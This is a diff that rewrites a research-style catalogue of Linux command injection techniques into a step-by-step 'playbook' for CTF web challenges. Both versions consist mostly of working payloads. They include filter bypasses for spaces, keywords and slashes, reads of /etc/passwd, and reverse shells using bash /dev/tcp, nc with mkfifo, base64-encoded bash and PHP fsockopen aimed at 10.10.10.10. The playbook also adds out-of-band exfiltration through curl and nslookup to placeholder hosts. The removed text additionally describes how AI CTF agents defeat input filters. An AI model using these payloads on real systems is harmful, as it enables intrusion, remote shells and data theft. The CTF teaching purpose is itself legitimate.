@@ -1,164 +1,145 @@
-Linux Command Injection Techniques for AI CTF Agent Research
-Research Disclaimer: This document catalogs command injection payloads and bypass techniques observed in CTF environments and academic agent evaluations. It is intended for defensive research, AI agent benchmarking, and security education. GitHub permits dual-use security research content when properly disclosed. Do not deploy these techniques against systems you do not own or have explicit authorization to test.
+# Linux Command Injection Playbook
 
-Overview
-Command injection remains a core vulnerability class in web CTF challenges, and AI agents evaluated on such tasks must demonstrate proficiency in shell syntax manipulation, filter evasion, and payload construction. Recent research on LLM-based CTF agents (e.g., AutoPT, STRIATUM-CTF, CTFExplorer) shows that agents frequently encounter blacklist filters, space restrictions, and keyword blocking—requiring the same bypass techniques documented in human security literature. This document consolidates the most widely used Linux command injection primitives and bypass methods relevant to agent evaluation.
+A step-by-step playbook for command injection in CTF web challenges. Work top
+to bottom: confirm injection, identify the filter, then pick the matching
+bypass. Each section says what to try and when it applies.
 
-1. Basic Command Chaining
-Command injection occurs when an application passes unsanitized user input to a system shell. The following operators enable command sequencing:
+Only use this on targets you are authorized to test (CTFs, labs, your own apps).
 
-Operator	Behavior	Example
-;	Sequential execution	8.8.8.8; cat /etc/passwd
-&&	Execute if first succeeds	ping -c1 8.8.8.8 && whoami
-||	Execute if first fails	ping -c1 invalid || id
-|	Pipe output	echo test | grep test
-&	Background execution	sleep 10 &
-Agent relevance: CTFExplorer case studies show agents successfully identifying command interpretation by observing error messages like sh: 3: : Permission denied, then escalating to chaining operators.
+Further reading: [PayloadsAllTheThings: Command Injection](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Command%20Injection/README.md)
+and [HackTricks: Bypass Linux Restrictions](https://book.hacktricks.wiki/en/linux-hardening/bypass-bash-restrictions/index.html).
+To turn execution into a shell, see the [reverse shell playbook](reverse-shells.md).
 
-2. Space Bypass Techniques
-When space characters are filtered, the following alternatives are most widely used:
+---
 
-${IFS} (Internal Field Separator)
-bash
-cat${IFS}/etc/passwd
-cat$IFS/etc/passwd
-${IFS} is preferred over $IFS for reliability in commands like ls and wget.
+## 0. Spot the candidate
 
-Input Redirection
-bash
-cat</etc/passwd
-sh</dev/tcp/127.0.0.1/4242
-The < character instructs the shell to read file contents, eliminating the need for a space before the filename.
+Look for any input that could reach a shell: a host/IP to ping, a filename to
+convert or archive, a DNS lookup, a git/curl wrapper, an "export" or "backup"
+feature. If source is provided, grep for the sinks: `system`, `exec`, `popen`,
+`shell_exec`, `passthru`, `proc_open`, `os.system`, `subprocess` with
+`shell=True`, `child_process.exec`, backticks, `Runtime.exec`.
 
-Brace Expansion
-In some shells, brace expansion generates arbitrary strings treated as separate arguments.
+## 1. Confirm injection
 
-Agent relevance: CTFExplorer documents Agent 4 testing cat${IFS}/flag.txt as a standard bypass attempt during filter characterization.
+Add a shell operator and a command whose effect you can see. Start with the
+ones that don't depend on the first command succeeding.
 
-3. Keyword and Path Bypasses
-Wildcard Substitution
-bash
-/bin/c?t /fl*        # /bin/cat /flag.txt
-/usr/bin/who*mi      # /usr/bin/whoami
-/usr/bin/p?ng        # /usr/bin/ping
-Quote Insertion
-bash
-"w"h"o"a"m"i        # whoami
-ech''o test          # echo test
-bas''e64             # base64
-Backslash Newlines
-bash
-p\
-i\
-n\
-g                    # ping
-Uninitialized Variables
-bash
-cat$u /etc$u/passwd$u    # cat /etc/passwd
-p${u}i${u}n${u}g          # ping
-String Transformations
-bash
-$(rev<<<'imaohw')                              # whoami
-bash<<<$(base64 -d<<<Y2F0IC9ldGMvcGFzc3dk)     # cat /etc/passwd
-Agent relevance: The CTFExplorer case study provides direct evidence of agent success using wildcard bypass. Agent 5 solved a challenge with:
+```bash
+8.8.8.8; id
+8.8.8.8 | id
+8.8.8.8 && id
+8.8.8.8 || id        # fires only if the first part fails
+$(id)                # command substitution, no separator needed
+`id`
+8.8.8.8%0aid         # URL-encoded newline, in an HTTP parameter
+```
 
-bash
-';/bin/c?t /fl*;'
-where /bin/c?t matched /bin/cat and /fl* matched /flag.txt, bypassing keyword filtering.
+| Operator | Behaviour |
+|---|---|
+| `;` | run the next command regardless |
+| `\|` | pipe the first command's output into the next |
+| `&&` | run the next only if the first succeeds |
+| `\|\|` | run the next only if the first fails |
+| `` ` `` / `$( )` | substitute a command's output inline |
+| `%0a` (newline) | end the current command, start a new one |
 
-4. Character Filter Bypasses
-Without Backslash and Slash
-bash
-cat `echo -e "\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64"`
-The echo -e command interprets hex escapes to produce /etc/passwd.
+No output returned? Confirm blind with a time delay (`; sleep 5`) or an
+out-of-band callback (`; curl http://you/$(id|base64)`), then jump to
+[section 6](#6-blind-no-output-returned).
 
-Execution Through $0
-bash
-echo whoami|$0
-$0 refers to the current shell, allowing command execution without invoking bash or sh directly.
+## 2. Spaces are filtered
 
-Fake Commands with Error Noise
-bash
-p$(u)i$(u)n$(u)g      # ping (with errors for "u")
-w`u`h`u`o`u`a`u`m`u`i  # whoami
-Uninitialized variables or backtick substitutions insert null strings, reconstructing the target command while generating harmless errors.
+```bash
+cat${IFS}/etc/passwd       # IFS is the field separator; ${IFS} is the most reliable
+cat${IFS%??}/etc/passwd    # when the literal {IFS} is also filtered
+X=$'\x20';cat${X}/etc/passwd
+cat</etc/passwd            # < reads the file, no space needed
+{cat,/etc/passwd}          # brace expansion splits into separate arguments
+```
 
-History Expansion
-bash
-!-1    # last command
-!-2    # penultimate command
-Useful when direct command strings are blocked but prior commands executed successfully.
+Prefer `${IFS}` over `$IFS` so the parser knows where the variable name ends.
 
-5. Reverse Shell Payloads
-Short TCP Reverse Shell
-bash
-(sh)0>/dev/tcp/10.10.10.10/443
-exec >&0
-Establishes a connection using bash's built-in /dev/tcp support without external binaries.
+## 3. A keyword or command name is blocked
 
-Base64-Encoded Payload
-bash
-echo "echo $(echo 'bash -i >& /dev/tcp/10.10.14.8/4444 0>&1' | base64 | base64)|ba''se''6''4 -''d|ba''se''64 -''d|b''a''s''h" | sed 's/ /${IFS}/g'
-Double-base64 encoding with quote insertion and $IFS substitution evades keyword filters and space restrictions simultaneously.
+Break up the word so the filter's string match fails but the shell still
+resolves it:
 
-PHP One-Liner (Web Context)
-php
-php -r '$sock=fsockopen("192.168.92.128",4242);exec("/bin/sh -i <&3 >&3 2>&3");'
-Commonly used after confirming PHP execution context in web challenges.
+```bash
+/bin/c?t /fl*          # globs: ? is one char, * is any run
+/???/c?t /????         # spell the whole path with no letters at all
+"w"h"o"a"m"i           # empty quotes vanish after parsing
+ec''ho test            # same, with single quotes
+w\h\o\a\m\i            # backslashes are dropped
+cat$u /etc$u/passwd    # an unset variable expands to nothing
+$(rev<<<'ftg/ tac')    # reverse a string the filter won't recognise
+echo${IFS}d2hvYW1p|base64${IFS}-d|bash   # decode the real command at runtime
+```
 
-6. Time-Based Blind Exfiltration
-When command output is not returned, timing side channels enable data extraction:
+Wildcards are usually the quickest win: `/bin/c?t /fl*` matches `/bin/cat` and
+`/flag.txt` without ever typing `cat` or `flag`.
 
-bash
-time if [ $(whoami|cut -c 1) == s ]; then sleep 5; fi
-This payload tests whether the first character of whoami output is s, sleeping 5 seconds if true. Iterating through character positions and values reconstructs the output.
+## 4. Slashes or other characters are filtered
 
-Agent relevance: Blind injection scenarios are particularly challenging for LLM agents, as they require sustained hypothesis testing across multiple requests. The CTFExplorer framework notes that agents benefit from critic interventions suggesting alternative techniques when standard output-based feedback is unavailable.
+```bash
+cat $(echo -e "\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64")   # /etc/passwd from hex
+cat ${HOME:0:1}etc${HOME:0:1}passwd                             # ${HOME:0:1} is "/"
+IFS=/;X=($(echo etc passwd));cat /${X[0]}/${X[1]}               # rebuild the path
+echo whoami|$0                                                  # $0 is the current shell
+```
 
-7. Bypass Decision Framework for Agent Evaluation
-Based on documented agent trajectories, the following decision sequence reflects how successful agents approach filter bypass:
+`${PATH:0:1}` and `${HOME:0:1}` both give `/` without a literal slash. `$0`
+re-invokes the shell when `sh` and `bash` are themselves blocked.
 
-Stage	Technique	When to Apply
-1	Basic ; or && chaining	No filtering observed
-2	${IFS} or < redirection	Space filtering detected
-3	Wildcards (?, *)	Keyword blacklist (e.g., cat, flag)
-4	Quote insertion / backslash newlines	Character-level filtering
-5	Base64 / rev / hex encoding	Strong keyword and pattern matching
-6	Time-based exfiltration	No output returned (blind)
-CTFExplorer's multi-agent case study demonstrates this progression: Agent 3 identified blacklist-based filtering via "Permission denied" errors, Agent 4 exhausted standard bypasses, and Agent 5 succeeded with wildcard globbing after a critic suggested untried techniques.
+## 5. Pop a shell
 
-8. Research Context: Why This Matters for AI CTF Agents
-Academic evaluations of LLM-based CTF agents reveal consistent patterns:
+Once a command runs, upgrade to an interactive shell. Full set in the
+[reverse shell playbook](reverse-shells.md); the ones that fit an injection
+point best:
 
-Tool integration: Frameworks like AutoPT and STRIATUM-CTF provide agents with execute_command or sandbox execution tools that invoke Linux commands directly.
+```bash
+bash -c 'bash -i >& /dev/tcp/10.10.10.10/4444 0>&1'
+rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc 10.10.10.10 4444 >/tmp/f
+# base64 so the shell keywords never appear in the payload:
+echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xMC4xMC80NDQ0IDA+JjE=|base64 -d|bash
+php -r '$s=fsockopen("10.10.10.10",4444);exec("sh <&3 >&3 2>&3");'   # confirmed PHP context
+```
 
-Filter characterization: Agents must systematically probe input validation to distinguish whitelist from blacklist filtering before selecting bypass techniques.
+## 6. Blind (no output returned)
 
-Knowledge transfer: Multi-agent architectures show improved success when critic agents inject bypass suggestions (e.g., wildcard patterns, alternative commands like tac, strings, xxd) during stalled exploration.
+When nothing comes back, read the answer one character at a time through a
+side channel.
 
-Failure modes: Agents sometimes hallucinate command syntax or misinterpret error streams, leading to cascading failures—a challenge addressed by protocol-mediated tool invocation in STRIATUM-CTF.
+```bash
+# timing: sleep only when the guess is right
+time if [ "$(whoami|cut -c1)" = "r" ]; then sleep 5; fi
+# out-of-band: exfiltrate over DNS/HTTP to a host you control
+curl http://you/$(id|base64)
+nslookup $(whoami).you.example.com
+```
 
-9. Ethical and Platform Compliance
-When publishing command injection research on GitHub:
+Script the loop: for each position, binary-search the character by its ASCII
+value so each byte costs about 7 requests instead of ~95.
 
-Include a disclaimer in README.md identifying potentially harmful content.
+## 7. Which bypass, when
 
-Provide a SECURITY.md with contact information for abuse inquiries.
+| You see | Try |
+|---|---|
+| no filtering | `;` or `\|` chaining, `$(...)` |
+| spaces blocked | `${IFS}`, `<`, `{cmd,arg}` |
+| command name blocked (`cat`, `flag`) | globs `?` `*`, quote/backslash splitting |
+| slashes/characters blocked | `${HOME:0:1}`, hex via `echo -e`, `$0` |
+| strong keyword matching | base64/rev/hex, decode at runtime |
+| no output | timing or out-of-band (DNS/HTTP) exfiltration |
 
-Frame content as defensive research—focus on detection, mitigation, and agent evaluation rather than exploit-ready deployment instructions.
+## Tools
 
-GitHub permits dual-use security content when it has educational value and is not used as attack infrastructure.
+`ffuf`/`wfuzz` to find the injectable parameter, Burp or `curl` to send
+payloads, an authoritative DNS logger or `interactsh` for out-of-band
+confirmation, and `commix` to automate detection and exploitation.
 
-References
-HackTricks: Bypass Linux Restrictions
+## Further reading
 
-CTFExplorer: Multi-Target Web CTF Benchmarking (Semantic Scholar)
-
-PayloadsAllTheThings: Command Injection
-
-AutoPT: Hierarchical Multi-Agent Framework (ArXiv)
-
-STRIATUM-CTF: Protocol-Driven Agentic Framework (ArXiv)
-
-GitHub Docs: Active Malware or Exploits Policy
-
+- [PayloadsAllTheThings: Command Injection](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Command%20Injection/README.md)
+- [HackTricks: Bypass Linux Restrictions](https://book.hacktricks.wiki/en/linux-hardening/bypass-bash-restrictions/index.html)
+- [GTFOBins](https://gtfobins.github.io/) for turning an allowed binary into a file read or shell
